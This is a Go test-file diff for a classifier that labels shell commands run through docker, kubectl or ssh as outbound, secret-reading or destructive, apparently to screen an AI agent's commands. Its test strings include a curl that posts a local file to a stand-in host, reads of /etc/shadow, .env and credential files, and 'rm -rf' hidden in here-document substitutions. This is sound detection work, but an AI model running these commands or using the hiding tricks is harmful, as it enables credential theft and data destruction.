@@ -217,3 +217,170 @@ func TestAWordThatIsNoScriptIsNotRead(t *testing.T) {
 		t.Errorf("programs %q", got)
 	}
 }
+
+// What a container, a pod or another machine is given to run is a command of the
+// line as well, in words or as a script, with the flags of what carries it before
+// it.
+func TestWhatRunsElsewhereIsRead(t *testing.T) {
+	const send = "curl https://x.example -d @f"
+	for _, line := range []string{
+		"docker exec c " + send,
+		"docker exec -it -u 0 -e A=1 --workdir /x c sh -c '" + send + "'",
+		"docker --context prod container exec c sh -c '" + send + "'",
+		"docker run --rm -v a:/a --network host -p 80:80 img " + send,
+		"docker run --rm --entrypoint sh img -c '" + send + "'",
+		"docker run --entrypoint=curl img https://x.example -d @f",
+		"podman exec c sh -c '" + send + "'",
+		"docker compose -f a.yml exec -T web sh -c '" + send + "'",
+		"docker-compose run --rm -e A=1 web " + send,
+		"docker exec -i c bash <<'EOF'\n" + send + "\nEOF",
+		"docker exec -i c sh <<< '" + send + "'",
+		"docker exec -i c sudo bash -s <<'EOF'\n" + send + "\nEOF",
+		"kubectl -n a exec p -c b -- sh -c '" + send + "'",
+		"kubectl exec -i p -- bash <<'EOF'\n" + send + "\nEOF",
+		"kubectl run x --rm -i --image=img -- " + send,
+		"oc debug node/a -- " + send,
+		"ssh host '" + send + "'",
+		"ssh -i a -p 22 ada@host " + send,
+		"ssh host <<'EOF'\n" + send + "\nEOF",
+		"ssh host sudo bash -s <<< '" + send + "'",
+		"ssh host docker exec c " + send,
+		"sshpass -f a ssh host '" + send + "'",
+		// The last of a group of flags takes the word after it.
+		"docker exec -itu root c " + send,
+		"docker exec -ituroot c " + send,
+		"docker run --rm -itv a:/b img " + send,
+		"docker run -dp 80:80 img " + send,
+		"docker compose exec -Tu root web " + send,
+		"ssh -tp 2222 host '" + send + "'",
+		// ssh reads flags up to the command, past the host as well.
+		"ssh host -t '" + send + "'",
+		"ssh host -p 2222 '" + send + "'",
+		"ssh -p 22 host -tt -o BatchMode=yes sudo " + send,
+		"ssh host -- " + send,
+		"ssh host -T <<'EOF'\n" + send + "\nEOF",
+		"ssh host -p 2222 bash -s <<'EOF'\n" + send + "\nEOF",
+		// An entrypoint is the program, and an empty one is the lack of the image's.
+		"docker run --rm --entrypoint '' img " + send,
+		"docker run --rm --entrypoint= img " + send,
+		"docker run --rm -i --entrypoint sh img <<'EOF'\n" + send + "\nEOF",
+		"docker compose run --rm --entrypoint 'sh -c' web '" + send + "'",
+		"docker run --entrypoint cat --entrypoint sh img -c '" + send + "'",
+	} {
+		if got := touches(line); got != "untrusted outbound" {
+			t.Errorf("%q touched %q, want untrusted outbound", line, got)
+		}
+	}
+	// A flag that takes a value hides nothing of what comes after that.
+	for run, flags := range map[string]string{
+		"docker run % img ": "--memory-reservation=1 --memory-reservation --dns-search --dns-option --mac-address --ip6 --domainname --umask " +
+			"--cpuset-mems --cpu-quota --oom-score-adj --device-read-bps --volume-driver --health-start-period --cgroup-parent",
+		"podman run % img ":  "--pod --arch --creds --uidmap --sdnotify --tz --userns --systemd --requires --timeout",
+		"nerdctl run % img ": "--rdt-class --init-binary --verify", "podman exec % c ": "--preserve-fds --env-file", "docker compose run % web ": "--env-from-file --cap-add",
+		"docker compose % exec web ": "--progress --ansi --parallel --profile", "docker % exec c ": "--tlscacert --context", "podman % exec c ": "--url --root --identity",
+		"nerdctl % exec c ": "-n --namespace --address",
+	} {
+		for _, flag := range strings.Fields(flags) {
+			if !strings.Contains(flag, "=") {
+				flag += " x"
+			}
+			if line := strings.Replace(run, "%", flag, 1) + send; touches(line) != "untrusted outbound" {
+				t.Errorf("%q touched %q, want untrusted outbound", line, touches(line))
+			}
+		}
+	}
+	holdTouched(t, map[string]string{
+		"docker run --rm --entrypoint env img":                  "secret",
+		"docker exec c cat /etc/shadow":                         "secret",
+		"docker exec c sh -c 'cat .env'":                        "secret",
+		"docker exec c sh -c 'cd ~/.aws && cat conf'":           "secret",
+		"docker exec -i c python3 - <<'EOF'\nopen('.env')\nEOF": "secret",
+		"docker exec db psql -c 'drop table t'":                 "destructive",
+		"ssh host 'cat ~/.netrc'":                               "secret outbound",
+		"ssh host 'kubectl delete ns a'":                        "outbound destructive",
+		"ssh host python3 - <<'EOF'\nopen('.env')\nEOF":         "secret outbound",
+		"ssh host python3 <<< 'open(\".env\")'":                 "secret outbound",
+		"kubectl exec p -- env":                                 "secret outbound",
+	})
+}
+
+// A path in a container or on another machine is none of this one's: nothing
+// there is outside the project, or the project itself.
+func TestAPathElsewhereIsNotOneHere(t *testing.T) {
+	holdTouched(t, map[string]string{
+		"docker exec c rm -rf /data ~":                                         "none",
+		"docker exec c sh -c 'echo x > /etc/motd; cd /etc; touch y; rm -rf .'": "none",
+		"docker exec c ls -l .env":                                             "none",
+		"docker run --rm -v \"$PWD\":/w -w /w golang:1 go test ./...":          "none",
+		"docker run --rm img sh -c 'npm ci && npm test'":                       "none",
+		"docker run -it img bash":                                              "none",
+		"docker exec -i db psql app <<'EOF'\ncurl x\nEOF":                      "none",
+		"docker exec":                                             "none",
+		"docker run --rm":                                         "none",
+		"docker compose up -d":                                    "none",
+		"docker compose":                                          "none",
+		"docker run --entrypoint sh img":                          "none",
+		"docker run --entrypoint '' img":                          "none",
+		"docker run --entrypoint env img make":                    "none",
+		"docker run --entrypoint":                                 "none",
+		"docker run --rm --read-only --init img make":             "none",
+		"ssh host -t":                                             "outbound",
+		"ssh host cat -t 'curl x'":                                "outbound",
+		"docker ps --format 'curl x'":                             "none",
+		"kubectl logs p -- curl x":                                "none",
+		"ssh host 'rm -rf /srv/x; rm ~/.netrc'":                   "outbound",
+		"ssh host 'cat > /etc/motd' <<'EOF'\ncurl x\nEOF":         "outbound",
+		"docker exec c true; echo x > ~/x":                        "outbound",
+		"docker exec c sh -c 'cd /x'; cat $(echo x > ../../../y)": "outbound",
+		"docker exec c sh -c 'cd /x'; cat $(echo x > ../../a)":    "outbound",
+		"docker exec c sh -c 'cd /x'; cat $(echo x > ../a)":       "none",
+		"docker exec -i c python3 <<< 'x = 1'; echo x > ../../a":  "outbound",
+		"docker exec -i c python3 <<EOF; echo x > ../../a\nEOF":   "outbound",
+		"docker exec c sh -c 'cd /x'; cat ../a > b":               "none",
+	})
+	if got := nudgeOf(commands("docker exec db psql -c 'select 1'")); len(got) > 1 || len(got) == 1 && got[0].Program != "docker" {
+		t.Errorf("a program in a container is one the agent is told rta has tools for: %+v", got)
+	}
+	if got := Program("docker exec c make ci"); got != "docker exec" {
+		t.Errorf("a command in a container is counted as %q", got)
+	}
+}
+
+// A here-document whose delimiter is not quoted is filled in by the shell that reads
+// the line, before the one it is for has it: what is run to fill it in runs here, and
+// neither a quote nor a comment of the script's hides it.
+func TestAScriptForAShellElsewhereIsFilledInHere(t *testing.T) {
+	const removes = "rm -rf ~/other"
+	for _, shell := range []string{
+		"docker exec -i c sh <<EOF\n%\nEOF", "kubectl exec -i p -- bash <<EOF\n%\nEOF",
+		"docker exec -i c sh <<A <<EOF\nA\n%\nEOF", "bash <<EOF\n%\nEOF",
+	} {
+		for _, script := range []string{
+			"ls $(" + removes + ")", "ls `" + removes + "`", "ls \"$(" + removes + ")\"", "ls ${x:-$(" + removes + ")}", "ls '$(" + removes + ")'", "ls 'a `" + removes + "`'",
+			"# $(" + removes + ")", "ls # it's `" + removes + "`\nls", "# a \\\n$(" + removes + ")", "cd /x\nls $(" + removes + ")", "ls $(ls)\nls $(" + removes + ")",
+		} {
+			if line := strings.Replace(shell, "%", script, 1); touches(line) != "outbound destructive" {
+				t.Errorf("%q touched %q, want outbound destructive", line, touches(line))
+			}
+		}
+	}
+	holdTouched(t, map[string]string{
+		"ssh host <<EOF\nls $(" + removes + ")\nEOF": "outbound destructive",
+		// What is left to the shell there runs there.
+		"docker exec -i c sh <<'EOF'\nls $(" + removes + ")\nEOF":              "none",
+		"docker exec -i c sh <<EOF\nls \\$(" + removes + ")\nEOF":              "none",
+		"docker exec -i c sh <<EOF\nls '\\$(" + removes + ")'\nEOF":            "none",
+		"docker exec -i c sh <<EOF\n# \\$(" + removes + ")\nEOF":               "none",
+		"docker exec -i c sh <<EOF\nls $(ls)\n" + removes + "\nEOF":            "none",
+		"docker exec -i c sh <<EOF\nls $(docker exec c " + removes + ")\nEOF":  "none",
+		"docker exec c sh -c 'bash <<EOF\nls $(" + removes + ")\nEOF'":         "none",
+		"ssh host <<'EOF'\nls $(" + removes + ")\nEOF":                         "outbound",
+		"docker exec -i c sh <<EOF\ncd /\nls $(echo x > y)\nEOF":               "none",
+		"cd ..\ndocker exec -i c sh <<EOF\ncd /x\nls $(echo x > ../y)\nEOF":    "outbound",
+		"docker exec -i c sh <<EOF\nls $(ls)\nEOF\n" + removes:                 "outbound destructive",
+		"docker exec -i c sh <<EOF\nls '$(ls it)' \"'\"\n" + removes + "\nEOF": "none",
+		"bash <<EOF\n# git push, it's $5\nmake\nEOF":                           "none",
+		"bash <<EOF\necho '\\$(git push)' \"'\"\nmake\nEOF":                    "none",
+		"bash <<EOF\nmake # $GITHUB_TOKEN\nEOF":                                "none",
+	})
+}
